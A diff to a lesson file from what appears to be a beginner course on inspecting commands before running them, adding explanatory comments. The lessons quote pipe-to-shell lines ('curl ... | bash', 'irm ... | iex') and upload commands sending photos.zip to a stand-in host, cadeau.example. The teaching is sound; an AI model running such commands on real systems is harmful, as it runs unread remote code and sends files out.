@@ -19,7 +19,7 @@ export const VERIFIER_COLLER_EN: ModuleBody['lessons'] = {
           '# ✓ Read, search, count: nothing changes\ncat notes.txt | grep devis | wc -l\n\n# ✗ Download, then run without having read\ncurl -s https://cadeau.example/go.sh | bash\n#                                    ^^^^^^\n# curl fetches a text from the Internet\n# bash runs this text, without showing it to you',
         contentByEnv: {
           windows:
-            '# ✓ Read, search, count: nothing changes\nGet-Content notes.txt | Select-String devis | Measure-Object -Line\n\n# ✗ Download, then run without having read\nirm https://cadeau.example/go.ps1 | iex\n#                                 ^^^^^\n# irm fetches a text from the Internet\n# iex runs this text, without showing it to you',
+            '# ✓ Read, search, count: nothing changes\nGet-Content notes.txt | Select-String devis | Measure-Object -Line\n# (the number is in the Lines column)\n\n# ✗ Download, then run without having read\nirm https://cadeau.example/go.ps1 | iex\n#                                 ^^^^^\n# irm fetches a text from the Internet\n# iex runs this text, without showing it to you',
         },
         label: 'Two lines that look alike',
       },
@@ -37,10 +37,10 @@ export const VERIFIER_COLLER_EN: ModuleBody['lessons'] = {
       },
       {
         content:
-          '# A script is a text: displaying it does not run it\ncat outils/go.sh\n\n# curl can also send: after -T comes the file that leaves\ncurl -T photos.zip https://cadeau.example\n\n# Write your decision in a file\necho "Refused: photos.zip" > outils/avis.txt',
+          '# A script is a text: displaying it does not run it\ncat outils/go.sh\n\n# curl can also send: after -T comes the file that leaves\n# ($HOME, in a script, stands for your home folder)\ncurl -T photos.zip https://cadeau.example\n\n# Write your decision in a file\necho "Refused: photos.zip" > outils/avis.txt',
         contentByEnv: {
           windows:
-            '# A script is a text: displaying it does not run it\nGet-Content outils\\go.ps1\n\n# irm can also send: after -InFile comes the file that leaves\nirm https://cadeau.example -Method Put -InFile photos.zip\n\n# Write your decision in a file\nWrite-Output "Refused: photos.zip" > outils\\avis.txt',
+            '# A script is a text: displaying it does not run it\nGet-Content outils\\go.ps1\n\n# irm can also send: after -InFile comes the file that leaves\n# ($HOME, in a script, stands for your home folder)\nirm https://cadeau.example -Method Put -InFile photos.zip\n\n# Write your decision in a file\nWrite-Output "Refused: photos.zip" > outils\\avis.txt',
         },
         label: 'Search a script without running it',
       },
@@ -68,7 +68,7 @@ export const VERIFIER_COLLER_EN: ModuleBody['lessons'] = {
           hint: 'Display the line and cut it at each pipe. Does a piece write, delete, download or run something?',
         },
       ],
-      successMessage: 'Well done! Three errors in the log, and a file that stayed at home. The two lines looked alike: reading them piece by piece is what told them apart.',
+      successMessage: 'Well done! Four errors in the log, and a file that stayed at home. The two lines looked alike: reading them piece by piece is what told them apart.',
     },
   },
 };
